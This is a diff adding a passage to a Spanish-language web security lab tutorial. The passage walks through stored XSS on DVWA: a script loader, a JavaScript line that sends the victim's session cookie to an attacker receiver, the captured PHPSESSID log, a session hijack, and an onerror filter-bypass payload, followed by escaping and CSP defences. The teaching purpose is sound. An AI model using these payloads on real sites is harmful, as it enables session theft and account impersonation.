@@ -650,6 +650,94 @@ profundidad.
     lista negra, que se evade con otros vectores (`<img src=x onerror=...>`); es la
     lección de por qué filtrar por lista negra no basta.
 
+![XSS almacenado: robar la sesión de otra víctima](assets/xss-almacenado-flujo.svg)
+
+??? example "Robo de sesión de punta a punta (almacenado)"
+    El `alert` solo prueba que corre JS. El impacto real es **robar la cookie de
+    sesión** de la víctima y suplantarla. Tres piezas:
+
+    - **DVWA** (`localhost:8081`): la app vulnerable; guarda y sirve el script.
+    - **Navegador de la víctima**: ejecuta el script y lee su cookie.
+    - **Receptor** (`localhost:9000`): el servidor del atacante que recibe la
+      cookie. Es un `python3 -m http.server 9000` sobre `lab/xss-receptor/`.
+
+    **1 · El atacante inyecta la trampa.** En el guestbook (XSS stored, Low) firma
+    un mensaje con un cargador que trae su script desde el receptor:
+
+    ```
+    <script src=//localhost:9000/x.js></script>
+    ```
+
+    Se guarda en la base. En la lista sale como un mensaje **vacío**: una etiqueta
+    `<script>` no pinta texto.
+
+    ![La trampa guardada: el mensaje se ve vacío](assets/xss-stored-trampa.png)
+
+    El `x.js` que sirve el receptor hace el robo:
+
+    ```js
+    new Image().src = "http://localhost:9000/c?" + encodeURIComponent(document.cookie);
+    ```
+
+    Asignar un `src` dispara una petición a esa URL (como al cargar una imagen),
+    llevando la cookie en la query. Silencioso, sin alert.
+
+    **2 · La víctima cae.** Otro usuario, en otro navegador y con su propia sesión,
+    abre el guestbook. Su navegador descarga `x.js` y lo ejecuta en el contexto de
+    DVWA. En la terminal del receptor caen dos líneas:
+
+    ```
+    GET /x.js
+    GET /c?PHPSESSID%3D...%3B%20security%3Dlow
+    ```
+
+    `%3D`=`=`, `%3B`=`;`, `%20`=espacio. Ahí está el `PHPSESSID` de la víctima,
+    fuera de DVWA.
+
+    **3 · El atacante suplanta.** Con ese `PHPSESSID`, en Burp Repeater pide una
+    página de DVWA cambiando la cookie por la robada. El servidor le sirve la
+    sesión de la víctima, sin contraseña:
+
+    ![Suplantación: el atacante navega como la víctima](assets/xss-stored-suplantacion.png)
+
+    La página responde con "Username: gordonb": el atacante es otro usuario sin
+    saber su clave. Funciona porque la sesión se identifica solo por el `PHPSESSID`,
+    y porque la cookie no trae `HttpOnly` (si lo trajera, `document.cookie` no la
+    leería).
+
+??? example "Las defensas que fallan: Medium y High"
+    **Medium.** El servidor filtra `<script>` con una lista negra: lo borra del
+    texto, así que el payload directo ya no corre. Pero una lista negra solo tapa lo
+    que enumera, y se evade con un vector que ejecuta JS sin la palabra `script`:
+
+    ```
+    <img src=x onerror=alert(1)>
+    ```
+
+    La imagen `x` no existe, la carga falla, y el navegador ejecuta el `onerror`.
+    La lección: filtrar por lista negra no basta, siempre queda un vector fuera.
+
+    **High.** Filtro más estricto (quita variantes de `script` con una expresión
+    regular), pero sigue siendo lista negra, y hay vectores que la sortean. El
+    enfoque está mal de raíz: enumerar lo malo nunca es completo.
+
+??? example "La defensa: escapar la salida"
+    El arreglo no es filtrar la entrada, es **escapar la salida** según el contexto
+    donde el dato se imprime. En PHP, al meterlo en HTML:
+
+    ```php
+    echo htmlspecialchars($comentario);
+    ```
+
+    Entonces el navegador muestra el `<script>` como **texto**, letra por letra, en
+    vez de ejecutarlo. El contexto manda: el escape para HTML no sirve si el dato
+    cae dentro de un atributo o de JavaScript; cada contexto tiene el suyo.
+
+    Como defensa en profundidad, **CSP** (Content-Security-Policy): una cabecera que
+    le dice al navegador de qué orígenes puede cargar y ejecutar scripts. Bien
+    puesta, aunque se cuele un `<script src=//atacante/>`, el navegador se niega a
+    cargarlo.
+
 ## 6 · APIs: JWT e IDOR
 
 El otro subpatrón de la sección 3: datos leídos como **identidad o permiso**. Dos
